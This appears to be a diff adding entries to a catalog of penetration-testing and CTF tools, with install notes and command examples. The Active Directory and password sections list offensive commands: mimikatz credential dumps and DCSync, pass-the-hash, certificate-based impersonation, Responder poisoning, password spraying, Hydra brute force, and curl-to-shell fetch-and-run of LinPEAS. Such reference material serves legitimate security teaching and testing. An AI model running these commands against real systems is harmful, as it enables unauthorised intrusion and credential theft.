+      "summary": "Graphs Active Directory (and Azure) relationships to reveal attack paths to high-value targets. BloodHound CE is the current community edition; data is collected by SharpHound (Windows) or bloodhound-ce-python (remote).",
+      "install": "Server (CE): run via the official docker-compose. Collectors - `pipx install bloodhound-ce` gives `bloodhound-ce-python`; SharpHound is a separate download. (Legacy BloodHound 4.x uses `bloodhound-python`.)",
+      "basics": [
+        {
+          "title": "Start the CE server (Docker)",
+          "command": "curl -L https://ghst.ly/getbhce | docker compose -f - up"
+        },
+        {
+          "title": "Collect remotely (CE ingestor)",
+          "command": "bloodhound-ce-python -u <user> -p <pass> -d <domain> -ns <dc-ip> -c All"
+        },
+        {
+          "title": "Collect on a domain host (SharpHound)",
+          "command": "SharpHound.exe -c All"
+        },
+        {
+          "title": "Ingest the data",
+          "command": "# upload the resulting .zip in the BloodHound CE web UI"
+        },
+        {
+          "title": "Find paths",
+          "command": "# use built-in queries: Shortest Paths to Domain Admins, Kerberoastable users, etc."
+        }
+      ],
+      "interfacing": "CE is a web app (Postgres + Neo4j) you feed collector .zip files; legacy GUI loads JSON directly into Neo4j. Use the pre-built and custom Cypher queries to find paths, then execute them with NetExec/Impacket/Certipy/Rubeus. Match the collector to the server: bloodhound-ce-python for CE, bloodhound-python only for legacy 4.2/4.3.",
+      "docs": [
+        {
+          "name": "BloodHound CE docs",
+          "url": "https://bloodhound.specterops.io/"
+        }
+      ]
+    },
+    {
+      "id": "certipy",
+      "name": "Certipy",
+      "url": "https://github.com/ly4k/Certipy",
+      "icon": "lucide:key-round",
+      "category": "active-directory",
+      "summary": "Enumerates and abuses Active Directory Certificate Services (AD CS) misconfigurations - the ESC1-ESC16 attack classes - to obtain certificates and escalate to domain compromise.",
+      "install": "`pipx install certipy-ad` (the maintained package; the command is `certipy`).",
+      "basics": [
+        {
+          "title": "Find vulnerable templates",
+          "command": "certipy find -u user@domain -p pass -dc-ip <dc> -vulnerable -stdout"
+        },
+        {
+          "title": "Request a cert (ESC1 abuse)",
+          "command": "certipy req -u user@domain -p pass -ca <CA> -template <tpl> -upn administrator@domain"
+        },
+        {
+          "title": "Authenticate with the cert (get TGT/NT hash)",
+          "command": "certipy auth -pfx administrator.pfx -dc-ip <dc>"
+        },
+        {
+          "title": "Shadow Credentials",
+          "command": "certipy shadow auto -u user@domain -p pass -account <target>"
+        }
+      ],
+      "interfacing": "`find -vulnerable` tags each ESC class; chain req then auth to turn a cert into a TGT or NT hash, then feed that to Impacket/NetExec. Supports Kerberos (-k) and pass-the-hash. Works hand-in-hand with BloodHound's ADCS edges.",
+      "docs": [
+        {
+          "name": "Certipy wiki",
+          "url": "https://github.com/ly4k/Certipy/wiki"
+        }
+      ]
+    },
+    {
+      "id": "rubeus",
+      "name": "Rubeus",
+      "url": "https://github.com/GhostPack/Rubeus",
+      "icon": "lucide:key",
+      "category": "active-directory",
+      "summary": "A Windows/.NET toolset for raw Kerberos abuse: ticket requests, Kerberoasting, AS-REP roasting, overpass-the-hash, pass-the-ticket and delegation attacks, run on a domain-joined or foothold host.",
+      "install": "No package - compile from source with Visual Studio, or use a precompiled Rubeus.exe (e.g. from SharpCollection). Runs on the Windows target.",
+      "basics": [
+        {
+          "title": "Kerberoast",
+          "command": "Rubeus.exe kerberoast /outfile:hashes.txt"
+        },
+        {
+          "title": "AS-REP roast",
+          "command": "Rubeus.exe asreproast /format:hashcat"
+        },
+        {
+          "title": "Request a TGT (asktgt)",
+          "command": "Rubeus.exe asktgt /user:<u> /rc4:<ntlm> /ptt"
+        },
+        {
+          "title": "Overpass-the-hash + inject",
+          "command": "Rubeus.exe asktgt /user:<u> /aes256:<key> /ptt"
+        },
+        {
+          "title": "Monitor for tickets",
+          "command": "Rubeus.exe monitor /interval:5"
+        }
+      ],
+      "interfacing": "/ptt injects tickets into the current logon session for immediate use; /outfile + /format:hashcat produces crackable hashes. Pairs with mimikatz for ticket manipulation and with Impacket on the Linux side. Often loaded reflectively by C2 to avoid touching disk.",
+      "docs": [
+        {
+          "name": "Rubeus README",
+          "url": "https://github.com/GhostPack/Rubeus"
+        }
+      ]
+    },
+    {
+      "id": "mimikatz",
+      "name": "mimikatz",
+      "url": "https://github.com/gentilkiwi/mimikatz",
+      "icon": "lucide:key",
+      "category": "active-directory",
+      "summary": "The canonical Windows credential-extraction tool: dumps plaintext passwords, hashes and Kerberos tickets from memory, and performs pass-the-hash/ticket and DCSync attacks.",
+      "install": "No package - download the signed release from the GitHub repo and run mimikatz.exe on the Windows target (admin/SYSTEM required for most modules).",
+      "basics": [
+        {
+          "title": "Enable debug privilege",
+          "command": "privilege::debug"
+        },
+        {
+          "title": "Dump logon passwords/hashes",
+          "command": "sekurlsa::logonpasswords"
+        },
+        {
+          "title": "Pass-the-hash",
+          "command": "sekurlsa::pth /user:Administrator /domain:<d> /ntlm:<hash> /run:cmd.exe"
+        },
+        {
+          "title": "DCSync a user's hash",
+          "command": "lsadump::dcsync /user:<domain>\\\\krbtgt"
+        },
+        {
+          "title": "Export Kerberos tickets",
+          "command": "sekurlsa::tickets /export"
+        }
+      ],
+      "interfacing": "Requires SeDebugPrivilege/SYSTEM; run `privilege::debug` first. DCSync needs replication rights (often from a path BloodHound reveals). Golden/silver tickets from `kerberos::golden` enable persistence. Heavily signatured by AV/EDR - expect to need evasion or in-memory execution.",
+      "docs": [
+        {
+          "name": "mimikatz wiki",
+          "url": "https://github.com/gentilkiwi/mimikatz/wiki"
+        }
+      ]
+    },
+    {
+      "id": "responder",
+      "name": "Responder",
+      "url": "https://github.com/lgandx/Responder",
+      "icon": "lucide:radio-tower",
+      "category": "active-directory",
+      "summary": "A LLMNR/NBT-NS/mDNS poisoner and rogue authentication server that captures NetNTLM hashes (and can relay them) by answering broadcast name-resolution requests.",
+      "install": "Arch: `yay -S responder` (AUR). Kali/Debian: ships pre-installed (`responder`).",
+      "basics": [
+        {
+          "title": "Poison and capture on an interface",
+          "command": "sudo responder -I eth0"
+        },
+        {
+          "title": "Analyze-only (no poisoning)",
+          "command": "sudo responder -I eth0 -A"
+        },
+        {
+          "title": "Review captured hashes",
+          "command": "ls /usr/share/responder/logs/"
+        }
+      ],
+      "interfacing": "Captured NetNTLMv2 hashes crack with hashcat (mode 5600). To relay instead of crack, disable Responder's SMB and HTTP servers in Responder.conf and run impacket-ntlmrelayx alongside it. Use -A first to understand the environment before poisoning.",
+      "docs": [
+        {
+          "name": "Responder wiki",
+          "url": "https://github.com/lgandx/Responder/wiki"
+        }
+      ]
+    },
+    {
+      "id": "evil-winrm",
+      "name": "Evil-WinRM",
+      "url": "https://github.com/Hackplayers/evil-winrm",
+      "icon": "lucide:terminal",
+      "category": "active-directory",
+      "summary": "The standard WinRM shell for post-exploitation on Windows: interactive remote PowerShell with built-in upload/download, in-memory script/assembly loading and pass-the-hash support.",
+      "install": "Arch: `yay -S evil-winrm` (AUR, Ruby gem); or `gem install evil-winrm`. Kali/Debian: `sudo apt install evil-winrm`.",
+      "basics": [
+        {
+          "title": "Connect with creds",
+          "command": "evil-winrm -i <ip> -u Administrator -p 'Password1'"
+        },
+        {
+          "title": "Pass-the-hash",
+          "command": "evil-winrm -i <ip> -u Administrator -H <NTLM>"
+        },
+        {
+          "title": "Upload / download",
+          "command": "upload local.exe   # and: download C:\\\\loot.txt"
+        },
+        {
+          "title": "Load a .NET assembly in memory",
+          "command": "Invoke-Binary /path/Rubeus.exe"
+        },
+        {
+          "title": "With scripts/exe directories",
+          "command": "evil-winrm -i <ip> -u u -p p -s /scripts -e /exe"
+        }
+      ],
+      "interfacing": "Needs WinRM (5985/5986) open and the user in Remote Management Users. -s/-e set directories for built-in `menu` script/binary loading; Invoke-Binary and Bypass-4MSI help run tooling in memory. Works from NetExec-confirmed WinRM creds/hashes.",
+      "docs": [
+        {
+          "name": "Evil-WinRM README",
+          "url": "https://github.com/Hackplayers/evil-winrm"
+        }
+      ]
+    },
+    {
+      "id": "kerbrute",
+      "name": "Kerbrute",
+      "url": "https://github.com/ropnop/kerbrute",
+      "icon": "lucide:key",
+      "category": "active-directory",
+      "summary": "A fast Kerberos pre-auth tool to enumerate valid AD usernames and perform low-and-slow password spraying without triggering as many logon-failure events as SMB.",
+      "install": "Arch: `yay -S kerbrute-bin` (AUR); or download the release binary from GitHub.",
+      "basics": [
+        {
+          "title": "Enumerate valid users",
+          "command": "kerbrute userenum -d <domain> --dc <dc-ip> users.txt"
+        },
+        {
+          "title": "Password spray",
+          "command": "kerbrute passwordspray -d <domain> --dc <dc-ip> users.txt 'Spring2026!'"
+        },
+        {
+          "title": "Brute one user",
+          "command": "kerbrute bruteuser -d <domain> --dc <dc-ip> passwords.txt <user>"
+        }
+      ],
+      "interfacing": "userenum distinguishes valid accounts by Kerberos error codes (no logon event). Feed confirmed users into GetNPUsers (AS-REP roast) and into spraying. Respect lockout policy - spray one password across many users, not many passwords per user.",
+      "docs": [
+        {
+          "name": "Kerbrute README",
+          "url": "https://github.com/ropnop/kerbrute"
+        }
+      ]
+    },
+    {
+      "id": "peas",
+      "name": "LinPEAS / WinPEAS",
+      "url": "https://github.com/peass-ng/PEASS-ng",
+      "icon": "lucide:footprints",
+      "category": "post-exploitation",
+      "summary": "Privilege-escalation enumeration scripts for Linux (LinPEAS) and Windows (WinPEAS) that automatically hunt misconfigurations, credentials and known escalation vectors, colour-coding likely wins.",
+      "install": "No package - download from the PEASS-ng releases, or pull directly on target: `curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh`.",
+      "basics": [
+        {
+          "title": "Run LinPEAS",
+          "command": "./linpeas.sh | tee linpeas.out"
+        },
+        {
+          "title": "LinPEAS straight from memory",
+          "command": "curl -L .../linpeas.sh | sh"
+        },
+        {
+          "title": "Run WinPEAS",
+          "command": "winPEASx64.exe"
+        },
+        {
+          "title": "Focus a section",
+          "command": "./linpeas.sh -o SysI,Devs"
+        }
+      ],
+      "interfacing": "Red/yellow highlights flag the most promising findings (99% = near-certain vuln). Cross-reference flagged SUID/sudo entries with GTFOBins and Windows findings with LOLBAS. Save output (tee) for later review; run pspy alongside to catch cron/processes PEAS can't see statically.",
+      "docs": [
+        {
+          "name": "PEASS-ng repo",
+          "url": "https://github.com/peass-ng/PEASS-ng"
+        }
+      ]
+    },
+    {
+      "id": "pspy",
+      "name": "pspy",
+      "url": "https://github.com/DominicBreuker/pspy",
+      "icon": "lucide:eye",
+      "category": "post-exploitation",
+      "summary": "Watches Linux processes and filesystem events without root, exposing cron jobs, scheduled tasks and commands run by other users - a classic source of privesc leads.",
+      "install": "Arch: `yay -S pspy` or `pspy-bin` (AUR); or download a static pspy32/pspy64 binary from GitHub and drop it on target.",
+      "basics": [
+        {
+          "title": "Run (64-bit)",
+          "command": "./pspy64"
+        },
+        {
+          "title": "Verbose with file events",
+          "command": "./pspy64 -pf -i 1000"
+        },
+        {
+          "title": "Watch specific dirs",
+          "command": "./pspy64 -r /etc -r /tmp"
+        }
+      ],
+      "interfacing": "Leave it running while you wait for cron to fire; it reveals the full command line (often including passwords or writable scripts run as root). Combine with LinPEAS findings to confirm a scheduled, hijackable job. Static binary, no dependencies on target.",
+      "docs": [
+        {
+          "name": "pspy README",
+          "url": "https://github.com/DominicBreuker/pspy"
+        }
+      ]
+    },
+    {
+      "id": "hashcat",
+      "name": "hashcat",
+      "url": "https://hashcat.net/hashcat/",
+      "icon": "si:hashcat",
+      "category": "password",
+      "summary": "The leading GPU-accelerated password cracker, supporting hundreds of hash types with dictionary, rule, mask and hybrid attacks.",
+      "install": "Arch: `sudo pacman -S hashcat`. Kali/Debian: `sudo apt install hashcat`. (GPU drivers/OpenCL needed for full speed.)",
+      "basics": [
+        {
+          "title": "Dictionary attack",
+          "command": "hashcat -m 0 -a 0 hashes.txt rockyou.txt",
+          "note": "-m 0 = MD5; pick the mode for your hash type."
+        },
+        {
+          "title": "Dictionary + rules",
+          "command": "hashcat -m 1000 -a 0 ntlm.txt rockyou.txt -r rules/best64.rule"
+        },
+        {
+          "title": "Mask (brute) attack",
+          "command": "hashcat -m 0 -a 3 hashes.txt '?u?l?l?l?l?d?d'"
+        },
+        {
+          "title": "NetNTLMv2 (from Responder)",
+          "command": "hashcat -m 5600 ntlmv2.txt rockyou.txt"
+        },
+        {
+          "title": "Kerberoast TGS-REP",
+          "command": "hashcat -m 13100 kerb.txt rockyou.txt"
+        },
+        {
+          "title": "Show cracked results",
+          "command": "hashcat -m 1000 ntlm.txt --show"
+        },
+        {
+          "title": "Benchmark a mode",
+          "command": "hashcat -b -m 1000"
+        }
+      ],
+      "interfacing": "Identify the hash type first (hashid/name-that-hash) to pick -m. Potfile caches cracked hashes; --show re-reads them. Modes to remember: 1000 NTLM, 5600 NetNTLMv2, 13100 Kerberoast, 18200 AS-REP, 22000 WPA. Feed roasted hashes straight from Impacket/NetExec/Responder.",
+      "docs": [
+        {
+          "name": "hashcat wiki",
+          "url": "https://hashcat.net/wiki/"
+        },
+        {
+          "name": "Example hashes/modes",
+          "url": "https://hashcat.net/wiki/doku.php?id=example_hashes"
+        }
+      ]
+    },
+    {
+      "id": "john",
+      "name": "John the Ripper",
+      "url": "https://www.openwall.com/john/",
+      "icon": "lucide:key-round",
+      "category": "password",
+      "summary": "A versatile CPU password cracker whose 'jumbo' build bundles dozens of *2john helpers to extract crackable hashes from files (zip, pdf, ssh keys, hashes, etc.).",
+      "install": "Arch: `sudo pacman -S john` (jumbo). Kali/Debian: `sudo apt install john`.",
+      "basics": [
+        {
+          "title": "Autodetect + wordlist",
+          "command": "john --wordlist=rockyou.txt hashes.txt"
+        },
+        {
+          "title": "Specify a format",
+          "command": "john --format=nt --wordlist=rockyou.txt ntlm.txt"
+        },
+        {
+          "title": "Show cracked",
+          "command": "john --show hashes.txt"
+        },
+        {
+          "title": "Extract a hash from a ZIP",
+          "command": "zip2john secret.zip > zip.hash"
+        },
+        {
+          "title": "Extract from an SSH key",
+          "command": "ssh2john id_rsa > key.hash"
+        },
+        {
+          "title": "Incremental (brute) mode",
+          "command": "john --incremental hashes.txt"
+        }
+      ],
+      "interfacing": "The *2john family (zip2john, pdf2john, ssh2john, keepass2john, ...) turns protected files into hashes John or hashcat can crack. Use --format when autodetect is ambiguous. Good where no GPU is available or for the file-format helpers even if you then crack with hashcat.",
+      "docs": [
+        {
+          "name": "John documentation",
+          "url": "https://www.openwall.com/john/doc/"
+        }
+      ]
+    },
+    {
+      "id": "hydra",
+      "name": "Hydra",
+      "url": "https://github.com/vanhauser-thc/thc-hydra",
+      "icon": "lucide:key",
+      "category": "password",
+      "summary": "A fast online (network) login brute-forcer supporting many protocols - SSH, FTP, HTTP forms, RDP, SMB and more - for credential attacks against live services.",
+      "install": "Arch: `sudo pacman -S hydra`. Kali/Debian: `sudo apt install hydra`.",
+      "basics": [
+        {
+          "title": "SSH",
+          "command": "hydra -l root -P rockyou.txt ssh://<target>"
+        },
+        {
+          "title": "FTP with user list",
+          "command": "hydra -L users.txt -P pass.txt ftp://<target>"
+        },
+        {
+          "title": "HTTP POST form",
+          "command": "hydra -l admin -P rockyou.txt <target> http-post-form '/login:user=^USER^&pass=^PASS^:F=Invalid'"
+        },
+        {
+          "title": "HTTP basic auth",
+          "command": "hydra -L users.txt -P pass.txt <target> http-get /admin"
+        },
+        {
+          "title": "Throttle threads",
+          "command": "hydra -t 4 -l user -P pass.txt ssh://<target>"
+        }
+      ],
+      "interfacing": "For http-post-form you must supply the path, the body with ^USER^/^PASS^, and a failure (F=) or success (S=) string. Lower -t against rate-limited or lockout-prone services. Online cracking only - use hashcat/john for captured hashes.",
+      "docs": [
+        {
+          "name": "Hydra README",
+          "url": "https://github.com/vanhauser-thc/thc-hydra"
+        }
+      ]
+    },
+    {
+      "id": "cyberchef",
+      "name": "CyberChef",
+      "url": "https://gchq.github.io/CyberChef/",
+      "icon": "lucide:chef-hat",
+      "category": "crypto",
+      "summary": "A browser-based 'cyber swiss-army knife' for data transformation: chain operations (base64, XOR, hex, ciphers, hashing, compression, regex) into a visual recipe. Runs fully client-side and offline.",
+      "install": "Use the hosted version at gchq.github.io/CyberChef, or download a release build from the GitHub repo to run locally/offline.",
+      "basics": [
+        {
+          "title": "Decode base64",
+          "command": "# drag 'From Base64' into the recipe"
+        },
+        {
+          "title": "XOR brute force",
+          "command": "# 'XOR Brute Force' to recover a single-byte key"
+        },
+        {
+          "title": "Magic auto-detect",
+          "command": "# the 'Magic' operation guesses likely encodings"
+        },
+        {
+          "title": "Chain operations",
+          "command": "# e.g. From Hex -> Gunzip -> From Base64 in one recipe"
+        }
+      ],
+      "interfacing": "Recipes can be saved/shared as a URL, and the whole app runs offline. Use 'Magic' when you don't know the encoding, then refine the recipe manually. Ideal for CTF forensics/crypto triage before scripting the final solution.",
+      "docs": [
+        {
+          "name": "CyberChef wiki",
+          "url": "https://github.com/gchq/CyberChef/wiki"
+        }
+      ]
+    },
+    {
+      "id": "pwntools",
+      "name": "pwntools",
+      "url": "https://github.com/Gallopsled/pwntools",
+      "icon": "si:python",
+      "category": "binary",
+      "summary": "The de-facto Python CTF/exploit-development framework: process and remote I/O, packing, ELF/ROP helpers, shellcode and format-string tooling in one library.",
+      "install": "`pipx install pwntools` (or `pip install pwntools`). Arch: `python-pwntools` in the repos.",
+      "basics": [
+        {
+          "title": "Template",
+          "command": "from pwn import *"
+        },
+        {
+          "title": "Local vs remote target",
+          "command": "io = process('./chall')  # or: io = remote('host', 1337)"
+        },
+        {
+          "title": "Set context",
+          "command": "context.binary = './chall'  # sets arch/bits/endianness"
+        },
+        {
+          "title": "Pack an address",
+          "command": "payload = flat(b'A'*40, p64(0xdeadbeef))"
+        },
+        {
+          "title": "Interact after exploit",
+          "command": "io.sendline(payload); io.interactive()"
+        },
+        {
+          "title": "Build a ROP chain",
+          "command": "rop = ROP(context.binary); rop.call('system', [next(elf.search(b'/bin/sh'))])"
+        }
+      ],
+      "interfacing": "Switching process() to remote() lets one script run locally and against the challenge server. Integrates with GDB via `gdb.attach(io)` for debugging. ELF/ROP/shellcraft modules automate offset and gadget work. The standard harness for pwnable.tw / pwn.college exploits.",
+      "docs": [
+        {
+          "name": "pwntools docs",
+          "url": "https://docs.pwntools.com/"
+        }
+      ]
+    },
+    {
+      "id": "gdb-pwndbg",
+      "name": "GDB + pwndbg / GEF",
+      "url": "https://github.com/pwndbg/pwndbg",
+      "icon": "lucide:bug-play",
+      "category": "binary",
+      "summary": "GDB with an exploit-dev plugin (pwndbg or GEF) that adds context views, heap analysis, pattern/offset helpers and ROP tooling - the core dynamic-analysis setup for pwn.",
+      "install": "Arch: `sudo pacman -S gdb pwndbg` (GEF: `sudo pacman -S gef`). Or install pwndbg/GEF from their repos; load via ~/.gdbinit.",
+      "basics": [
+        {
+          "title": "Debug a binary",
+          "command": "gdb ./chall"
+        },
+        {
+          "title": "Run with args/stdin",
+          "command": "run < input.txt"
+        },
+        {
+          "title": "Find offset to EIP/RIP (pwndbg)",
+          "command": "cyclic 200   # then: cyclic -l <value>"
+        },
+        {
+          "title": "Examine memory",
+          "command": "x/40gx $rsp"
+        },
+        {
+          "title": "Heap inspection (pwndbg)",
+          "command": "heap  # and: bins"
+        },
+        {
+          "title": "Attach to a running process",
+          "command": "gdb -p <pid>"
+        }
+      ],
+      "interfacing": "pwndbg/GEF auto-display registers, stack, disassembly and backtrace on each stop. `cyclic`/`pattern` solve EIP offsets; `rop`/`ropper` integration finds gadgets. Attach from pwntools with `gdb.attach(io, 'b *main')` to script-then-debug. Match the challenge libc for accurate heap behaviour.",
+      "docs": [
+        {
+          "name": "pwndbg docs",
+          "url": "https://pwndbg.re/pwndbg/latest/"
+        }
+      ]
+    },
+    {
+      "id": "ropgadget",
+      "name": "ROPgadget",
+      "url": "https://github.com/JonathanSalwan/ROPgadget",
+      "icon": "lucide:binary",
+      "category": "binary",
+      "summary": "Scans binaries for ROP/JOP gadgets and can auto-build simple ROP chains, used to defeat NX by chaining existing code.",
+      "install": "Arch: `sudo pacman -S rop-gadget` (package `ropgadget`). Or `pipx install ropgadget`. (Alternatives: `ropper`.)",
+      "basics": [
+        {
+          "title": "List all gadgets",
+          "command": "ROPgadget --binary ./chall"
+        },
+        {
+          "title": "Filter for a gadget",
+          "command": "ROPgadget --binary ./chall --only 'pop|ret'"
+        },
+        {
+          "title": "Find a string",
+          "command": "ROPgadget --binary ./chall --string '/bin/sh'"
+        },
+        {
+          "title": "Auto-build a chain",
+          "command": "ROPgadget --binary ./chall --ropchain"
+        }
+      ],
+      "interfacing": "Pipe gadget output into your pwntools exploit, or let pwntools' ROP() class consume the binary directly. Use --only to narrow to the pop/ret gadgets you need. Pairs with checksec to confirm NX/PIE before committing to a ROP approach.",
+      "docs": [
+        {
+          "name": "ROPgadget README",
+          "url": "https://github.com/JonathanSalwan/ROPgadget"
+        }
+      ]
+    },
+    {
+      "id": "checksec",
+      "name": "checksec",
+      "url": "https://github.com/slimm609/checksec.sh",
+      "icon": "lucide:shield-check",
+      "category": "binary",
+      "summary": "Reports the exploit mitigations compiled into a binary - NX, stack canary, PIE, RELRO, Fortify - so you know which exploitation techniques are viable.",
+      "install": "Arch: `sudo pacman -S checksec`. Kali/Debian: `sudo apt install checksec`. (pwntools also ships a `checksec` via `context.binary`.)",
+      "basics": [
+        {
+          "title": "Check a binary",
+          "command": "checksec --file=./chall"
+        },
+        {
+          "title": "Check a running process",
+          "command": "checksec --pid=<pid>"
+        },
+        {
+          "title": "Check all libs of a proc",
+          "command": "checksec --proc-all"
+        }
+      ],
+      "interfacing": "Run it first on every pwn target: no canary means straightforward stack smashing; PIE means you need a leak; Partial RELRO leaves the GOT writable. The result dictates whether you go ret2win, ret2libc, ROP or GOT-overwrite.",
+      "docs": [
+        {
+          "name": "checksec README",
+          "url": "https://github.com/slimm609/checksec.sh"
+        }
+      ]
+    },
+    {
+      "id": "ghidra",
+      "name": "Ghidra",
+      "url": "https://ghidra-sre.org",
+      "icon": "lucide:binary",
+      "category": "reversing",
+      "summary": "The NSA's free, open-source software reverse-engineering suite with a strong multi-architecture decompiler, cross-references, scripting and collaborative projects.",
+      "install": "Arch: `sudo pacman -S ghidra`. Otherwise download the release from ghidra-sre.org (needs a JDK).",
+      "basics": [
+        {
+          "title": "Create a project and import",
+          "command": "# File > New Project, then import the binary and run auto-analysis"
+        },
+        {
+          "title": "Decompile a function",
+          "command": "# double-click a function; the Decompiler pane shows C-like pseudocode"
+        },
+        {
+          "title": "Navigate xrefs",
+          "command": "# right-click a symbol > References to find callers/uses"
+        },
+        {
+          "title": "Rename/retype for clarity",
+          "command": "# L to rename, Ctrl+L to set a variable's type"
+        },
+        {
+          "title": "Script it",
+          "command": "# Window > Script Manager for Java/Python (Ghidrathon) automation"
+        }
+      ],
+      "interfacing": "The decompiler is the main workhorse for CTF reversing and malware triage. Headless analysis via `analyzeHeadless` enables batch/CI use. Ghidra scripts (Java, or Python via Ghidrathon) automate renaming, deobfuscation and data extraction. A free alternative to IDA Pro.",
+      "docs": [
+        {
+          "name": "Ghidra docs",
+          "url": "https://ghidra-sre.org/CheatSheet.html"
+        }
+      ]
+    },
+    {
+      "id": "radare2",
+      "name": "radare2 / rizin",
+      "url": "https://rizin.re",
+      "icon": "lucide:binary",
+      "category": "reversing",
+      "summary": "A scriptable command-line reverse-engineering framework for disassembly, debugging, patching and binary analysis. Rizin is a usability-focused fork (with the Cutter GUI).",
+      "install": "Arch: `sudo pacman -S radare2` (and/or `rizin`). Or install from the official installer script.",
+      "basics": [
+        {
+          "title": "Open and analyse",
+          "command": "r2 -A ./chall"
+        },
+        {
+          "title": "List functions",
+          "command": "afl"
+        },
+        {
+          "title": "Disassemble a function",
+          "command": "pdf @ main"
+        },
+        {
+          "title": "Seek to a symbol",
+          "command": "s sym.main"
+        },
+        {
+          "title": "Visual / graph mode",
+          "command": "VV  # press q to exit"
+        },
+        {
+          "title": "Debug mode",
+          "command": "r2 -d ./chall"
+        }
+      ],
+      "interfacing": "Commands compose (e.g. `pdf @ main`); scripts run with -i, and the r2pipe API drives it from Python/other languages. Rizin shares the command language and adds Cutter (Qt GUI) with the same engine as a Ghidra-style alternative. Steep syntax but extremely fast for quick analysis and patching.",
+      "docs": [
+        {
+          "name": "radare2 book",
+          "url": "https://book.rada.re/"
+        },
+        {
+          "name": "Rizin docs",
+          "url": "https://rizin.re/learn/"
+        }
+      ]
+    },
+    {
+      "id": "binwalk",
+      "name": "binwalk",
+      "url": "https://github.com/ReFirmLabs/binwalk",
+      "icon": "lucide:file-scan",
+      "category": "forensics",
+      "summary": "Analyses and extracts embedded files and filesystems from firmware images and arbitrary binary blobs by signature-scanning and carving.",
+      "install": "Arch: `sudo pacman -S binwalk`. Kali/Debian: `sudo apt install binwalk`.",
+      "basics": [
+        {
+          "title": "Signature scan",
+          "command": "binwalk firmware.bin"
+        },
+        {
+          "title": "Extract everything",
+          "command": "binwalk -e firmware.bin"
+        },
+        {
+          "title": "Recursive extraction",
+          "command": "binwalk -Me firmware.bin"
+        },
+        {
+          "title": "Entropy analysis",
+          "command": "binwalk -E firmware.bin"
+        }
+      ],
+      "interfacing": "-Me recursively carves nested archives/filesystems (watch disk usage). Entropy (-E) spots encrypted/compressed regions. Pair with firmware-mod-kit/jefferson/ubi_reader for squashfs/jffs2/ubifs. Common in hardware/IoT and forensics challenges; treat extracted contents as untrusted.",
+      "docs": [
+        {
+          "name": "binwalk README",
+          "url": "https://github.com/ReFirmLabs/binwalk"
+        }
+      ]
+    },
+    {
+      "id": "volatility3",
+      "name": "Volatility 3",
+      "url": "https://github.com/volatilityfoundation/volatility3",
+      "icon": "lucide:hard-drive",
+      "category": "forensics",
+      "summary": "The leading memory-forensics framework: extracts processes, network connections, injected code, credentials and artefacts from RAM captures. Volatility 3 drops the old profile system for automatic symbol resolution.",
+      "install": "Arch: `sudo pacman -S volatility3` (command `vol`). Or `pipx install volatility3`.",
+      "basics": [
+        {
+          "title": "List processes",
+          "command": "vol -f mem.raw windows.pslist"
+        },
+        {
+          "title": "Spot hidden/terminated procs",
+          "command": "vol -f mem.raw windows.psscan"
+        },
+        {
+          "title": "Process command lines",
+          "command": "vol -f mem.raw windows.cmdline"
+        },
+        {
+          "title": "Network connections",
+          "command": "vol -f mem.raw windows.netscan"
+        },
+        {
+          "title": "Dump a process",
+          "command": "vol -f mem.raw -o out/ windows.dumpfiles --pid 1234"
+        },
+        {
+          "title": "Linux plugins",
+          "command": "vol -f mem.lime linux.pslist"
+        }
+      ],
+      "interfacing": "Plugin namespaces are OS-prefixed (windows.*, linux.*, mac.*). Vol3 fetches symbol tables automatically - supply custom ISF JSON for unusual kernels. Carve credentials with windows.hashdump / lsadump, then crack with hashcat. Standard for DFIR challenges on CyberDefenders.",
+      "docs": [
+        {
+          "name": "Volatility 3 docs",
+          "url": "https://volatility3.readthedocs.io/"
+        }
+      ]
+    },
+    {
+      "id": "wireshark",
+      "name": "Wireshark / tshark",
+      "url": "https://www.wireshark.org",
+      "icon": "si:wireshark",
+      "category": "network",
+      "summary": "The standard network protocol analyser for capturing and dissecting traffic; tshark is its CLI for scripting and headless capture. Essential for PCAP analysis.",
+      "install": "Arch: `sudo pacman -S wireshark-qt` (GUI) / `wireshark-cli` (tshark). Kali/Debian: `sudo apt install wireshark tshark`.",
+      "basics": [
+        {
+          "title": "Open a capture (GUI)",
+          "command": "wireshark capture.pcap"
+        },
+        {
+          "title": "tshark read + display filter",
+          "command": "tshark -r capture.pcap -Y 'http.request'"
+        },
+        {
+          "title": "Live capture to file",
+          "command": "tshark -i eth0 -w live.pcap"
+        },
+        {
+          "title": "Extract fields",
+          "command": "tshark -r capture.pcap -T fields -e ip.src -e http.host"
+        },
+        {
+          "title": "Follow a TCP stream",
+          "command": "tshark -r capture.pcap -z follow,tcp,ascii,0 -q"
+        }
+      ],
+      "interfacing": "Display filters (-Y) differ from capture/BPF filters (-f). 'Follow TCP/HTTP Stream' reconstructs sessions; File > Export Objects pulls transferred files. tshark -T fields feeds data into scripts. Add your user to the wireshark group for non-root capture.",
+      "docs": [
+        {
+          "name": "Wireshark user guide",
+          "url": "https://www.wireshark.org/docs/wsug_html_chunked/"
+        },
+        {
+          "name": "Display filter reference",
+          "url": "https://www.wireshark.org/docs/dfref/"
+        }
+      ]
+    },
+    {
+      "id": "exiftool",
+      "name": "ExifTool",
+      "url": "https://exiftool.org",
+      "icon": "lucide:image",
+      "category": "forensics",
+      "summary": "Reads, writes and edits metadata in images, documents and media - a first stop for OSINT/forensics/stego challenges to pull hidden data from file metadata.",
+      "install": "Arch: `sudo pacman -S perl-image-exiftool`. Kali/Debian: `sudo apt install libimage-exiftool-perl`.",
+      "basics": [
+        {
+          "title": "Dump all metadata",
+          "command": "exiftool photo.jpg"
+        },
+        {
+          "title": "Specific tags",
+          "command": "exiftool -GPSLatitude -GPSLongitude photo.jpg"
+        },
+        {
+          "title": "Recursive over a directory",
+          "command": "exiftool -r ./images/"
+        },
+        {
+          "title": "Strip all metadata",
+          "command": "exiftool -all= photo.jpg"
+        },
+        {
+          "title": "Extract embedded thumbnail",
+          "command": "exiftool -b -ThumbnailImage photo.jpg > thumb.jpg"
+        }
+      ],
+      "interfacing": "GPS tags geolocate photos (OSINT); comment/author fields and embedded thumbnails often hide flags. Combine with binwalk/steghide when metadata hints at appended data. Can batch-edit metadata across directories.",
+      "docs": [
+        {
+          "name": "ExifTool docs",
+          "url": "https://exiftool.org/exiftool_pod.html"
+        }
+      ]
+    },
+    {
+      "id": "stego",
+      "name": "steghide / stegseek / zsteg",
+      "url": "https://github.com/RickdeJager/stegseek",
+      "icon": "lucide:scan-eye",
+      "category": "forensics",
